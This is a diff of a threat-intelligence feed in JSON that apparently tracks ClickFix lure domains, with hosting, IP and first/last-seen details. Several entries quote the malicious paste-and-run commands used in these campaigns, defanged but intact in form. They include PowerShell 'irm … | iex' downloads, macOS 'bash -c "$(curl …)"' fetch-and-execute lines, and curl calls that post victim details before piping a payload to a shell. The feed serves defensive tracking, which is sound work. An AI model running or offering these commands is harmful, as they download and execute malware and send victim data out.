-    "interseq.at"
-   ]
-  },
-  {
-   "indicator": "manalitour360.in",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Redirector",
-   "status": "online",
-   "first_seen": "2026-11-12",
-   "last_seen": "2026-11-14",
-   "last_online": "2026-12-03",
-   "offline_since": null,
-   "url": "https://manalitour360.in/",
-   "brand": null,
-   "product": null,
-   "hosting": "Hetzner",
-   "dns": "goviralhost.org",
-   "ip": "162.55.25.67",
-   "asn": "AS24940",
-   "org": "HETZNER-AS Hetzner Online GmbH, DE",
-   "country": "DE",
-   "ips": [
-    {
-     "ip": "162.55.25.67",
-     "asn": "AS24940",
-     "org": "HETZNER-AS Hetzner Online GmbH, DE",
-     "first_seen": "2026-11-12",
-     "last_seen": "2026-11-14"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "manalitour360.in",
-     "status": "online",
-     "first_seen": "2026-11-12",
-     "last_seen": "2026-11-14"
-    }
-   ],
-   "actor": null,
-   "actor_link": null,
-   "commands": [
-    "(irm 'hxxps[:]//j7tracker[.]gb[.]net/prolivdante1/[id]')|iex",
-    "(irm 'hxxps[:]//github[.]pw/danteproliv1/[id]')|iex",
-    "(irm 'hxxps[:]//github[.]pw/dan_proliv/[id]')|iex"
-   ],
-   "connects_to": [
-    "j7tracker.gb.net",
-    "github.pw",
-    "xorados.com",
-    "trek-72.com"
    ],
    "lure_from": [
     "interseq.at"
@@ -223537,10 +223473,12 @@
    "actor": null,
    "actor_link": null,
    "commands": [
-    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'e81mxh4u[.]dapeng[.]store/?ublib=05aab155-c55a-48c5-9a6f-[id]')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
-    "IRM fastly[.]jsdelivr[.]net/g\"h\"/jkdjkjg374/47f8-b361-[id]/6FC-5B-20-FA-7C | IEX"
+    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'e0gikujw[.]bulanfull[.]site/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "IRM gitlab[.]com/pas-quarenmjn/c586-45f1-b145-[id]/-/raw/main/ac70-[id] | IEX",
+    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'e81mxh4u[.]dapeng[.]store/?ublib=05aab155-c55a-48c5-9a6f-[id]')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
    ],
    "connects_to": [
+    "e0gikujw.bulanfull.site",
     "e81mxh4u.dapeng.store"
    ],
    "lure_from": []
@@ -224054,7 +223992,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-10-30",
-   "last_seen": "2026-12-01",
+   "last_seen": "2026-12-03",
    "last_online": "2026-12-03",
    "offline_since": null,
    "url": "https://orthoquick.it/",
@@ -224072,7 +224010,7 @@
      "asn": "AS52030",
      "org": "SERVERPLAN-AS Server Plan S.r.l., IT",
      "first_seen": "2026-10-30",
-     "last_seen": "2026-12-01"
+     "last_seen": "2026-12-03"
     }
    ],
    "hosts": [
@@ -224080,7 +224018,7 @@
      "host": "orthoquick.it",
      "status": "online",
      "first_seen": "2026-10-30",
-     "last_seen": "2026-12-01"
+     "last_seen": "2026-12-03"
     }
    ],
    "actor": null,
@@ -226882,10 +226820,12 @@
    "actor": null,
    "actor_link": null,
    "commands": [
-    "irm 'codes-veri[.]beer/[id]'|iex"
+    "irm 'codes-veri[.]beer/[id]'|iex",
+    "irm 'browse-gh-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
-    "codes-veri.beer"
+    "codes-veri.beer",
+    "browse-gh-codes.beer"
    ],
    "lure_from": []
   },
@@ -260438,10 +260378,12 @@
    "actor": null,
    "actor_link": null,
    "commands": [
-    "irm 'codes-veri[.]beer/[id]'|iex"
+    "irm 'codes-veri[.]beer/[id]'|iex",
+    "irm 'browse-gh-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
-    "codes-veri.beer"
+    "codes-veri.beer",
+    "browse-gh-codes.beer"
    ],
    "lure_from": []
   },
@@ -262501,12 +262443,12 @@
    "lure_from": [
     "interseq.at",
     "barabulkaaaa.org",
+    "newhurodl.org",
     "yaponovosh.org",
     "japlukarmore.org",
     "efreitorher.org",
     "hyuhyuyhy.org",
     "yellow-monkey.cfd",
-    "newhurodl.org",
     "nikogdatakonebilo.cc",
     "yaebalciganovvjopu.org"
    ]
@@ -275604,10 +275546,12 @@
    "actor": null,
    "actor_link": null,
    "commands": [
-    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '2y7yvwyg[.]aafigolikme[.]org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
-    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'ijycwgxq[.]10city[.]store/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
+    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'feo91j9m[.]ask-the-rehabber[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "IRM gitlab[.]com/mintrocket36/458c-890c-[id]/-/raw/main/9119-4c70-a883-[id] | IEX",
+    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '2y7yvwyg[.]aafigolikme[.]org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
    ],
    "connects_to": [
+    "feo91j9m.ask-the-rehabber.com",
     "2y7yvwyg.aafigolikme.org",
     "ijycwgxq.10city.store"
    ],
@@ -281827,6 +281771,7 @@
     "IRM fastly[.]jsdelivr[.]net/g\"h\"/sdedyk172/ad8f6908-5019-42ff-a88e-[id]/9cc8ac42-ee34-4250-bfee-[id] | IEX"
    ],
    "connects_to": [
+    "48hsdz3t.ask-the-rehabber.com",
     "4z3ywbye.flex0.store",
     "b4uhsrhe.gamev.store",
     "cojcomee.kevg.store",
@@ -286542,6 +286487,7 @@
     "IRM fastly[.]jsdelivr[.]net/g\"h\"/sdedyk172/ad8f6908-5019-42ff-a88e-[id]/9cc8ac42-ee34-4250-bfee-[id] | IEX"
    ],
    "connects_to": [
+    "izys2t7c.ask-the-rehabber.com",
     "p5kd5fck.flex0.store",
     "hhxpvy99.gamev.store",
     "30q62aa3.kevg.store",
@@ -290039,6 +289985,7 @@
     "IRM fastly[.]jsdelivr[.]net/g\"h\"/sdedyk172/ad8f6908-5019-42ff-a88e-[id]/9cc8ac42-ee34-4250-bfee-[id] | IEX"
    ],
    "connects_to": [
+    "1sbbr5fa.ask-the-rehabber.com",
     "uff1hjog.flex0.store",
     "vwwoh6a2.gamev.store",
     "dq6hgd23.kevg.store",
@@ -291604,6 +291551,7 @@
     "IRM fastly[.]jsdelivr[.]net/g\"h\"/sdedyk172/ad8f6908-5019-42ff-a88e-[id]/9cc8ac42-ee34-4250-bfee-[id] | IEX"
    ],
    "connects_to": [
+    "rcef36ch.ask-the-rehabber.com",
     "9ltmfdqy.flex0.store",
     "gdjvjqvz.gamev.store",
     "9fj372xq.kevg.store",
@@ -291657,6 +291605,7 @@
     "IRM fastly[.]jsdelivr[.]net/g\"h\"/sdedyk172/ad8f6908-5019-42ff-a88e-[id]/9cc8ac42-ee34-4250-bfee-[id] | IEX"
    ],
    "connects_to": [
+    "hobbvhae.ask-the-rehabber.com",
     "blz08hzs.flex0.store",
     "zs631ig9.gamev.store",
     "0ae9oeaw.kevg.store",
@@ -296785,6 +296734,7 @@
     "IRM fastly[.]jsdelivr[.]net/g\"h\"/sdedyk172/ad8f6908-5019-42ff-a88e-[id]/9cc8ac42-ee34-4250-bfee-[id] | IEX"
    ],
    "connects_to": [
+    "c3f30htl.ask-the-rehabber.com",
     "blsuw4uc.flex0.store",
     "azcnh6iw.gamev.store",
     "bq8c6tnh.kevg.store",
@@ -297449,7 +297399,9 @@
     "tlschssl22read.cc"
    ],
    "lure_from": [
-    "tthcsslread21.cc"
+    "tthcsslread21.cc",
+    "ttccssl20co.cc",
+    "ttctsslre20.cc"
    ]
   },
   {
@@ -297879,8 +297831,8 @@
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "curl -sL -d \"id=c4f6127b-1f66-40a6-9dfd-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fthenextrightmovenow.com%2F&os=Mac%2015&lastVisitAt=2026-12-01T14%3A32%3A39.483Z&lastShellAt=2026-12-01T14%3A32%3A39.483Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=44e3eefc-8b1c-4207-9e7a-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fthenextrightmovenow.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-01T14%3A22%3A35.692Z\"\" -d \"\"lastShellAt=2026-12-01T14%3A22%3A35.692Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -fsSL hxxps[:]//script-six-tawny[.]vercel[.]app/win | cmd\""
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=aad9c135-8329-4f60-adb0-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fthenextrightmovenow.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-03T17%3A05%3A55.493Z\"\" -d \"\"lastShellAt=2026-12-03T17%3A05%3A55.493Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -fsSL hxxps[:]//script-six-tawny[.]vercel[.]app/win | cmd\"",
+    "curl -sL -d \"id=c4f6127b-1f66-40a6-9dfd-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fthenextrightmovenow.com%2F&os=Mac%2015&lastVisitAt=2026-12-01T14%3A32%3A39.483Z&lastShellAt=2026-12-01T14%3A32%3A39.483Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh"
    ],
    "connects_to": [
     "fingerprint-veri.info"
@@ -297889,8 +297841,8 @@
     "api.ipquery.io",
     "tdssecure.beer",
     "codes-veri.beer",
-    "img-codes-cloude.info",
-    "browse-gh-codes.beer"
+    "browse-gh-codes.beer",
+    "img-codes-cloude.info"
    ]
   },
   {
@@ -305972,10 +305924,12 @@
    "actor": null,
    "actor_link": null,
    "commands": [
-    "irm 'codes-veri[.]beer/[id]'|iex"
+    "irm 'codes-veri[.]beer/[id]'|iex",
+    "irm 'browse-gh-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
-    "codes-veri.beer"
+    "codes-veri.beer",
+    "browse-gh-codes.beer"
    ],
    "lure_from": []
   },
@@ -335696,20 +335650,20 @@
    "product": null,
    "hosting": "Cloudflare (proxied)",
    "dns": "Cloudflare",
-   "ip": "188.114.96.3",
+   "ip": "188.114.97.3",
    "asn": "AS13335",
    "org": "CLOUDFLARENET - Cloudflare, Inc., US",
    "country": null,
    "ips": [
     {
-     "ip": "188.114.96.3",
+     "ip": "188.114.97.3",
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-11-15",
      "last_seen": "2026-12-03"
     },
     {
-     "ip": "188.114.97.3",
+     "ip": "188.114.96.3",
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-11-15",
@@ -338174,7 +338128,7 @@
    "product": null,
    "hosting": "ZXCS Stichting DIGI NL",
    "dns": "zxcs.be",
-   "ip": "2a06:2ec0:1::162",
+   "ip": "185.104.29.160",
    "asn": "AS206281",
    "org": "AS-ZXCS Stichting DIGI NL, NL",
    "country": "NL",
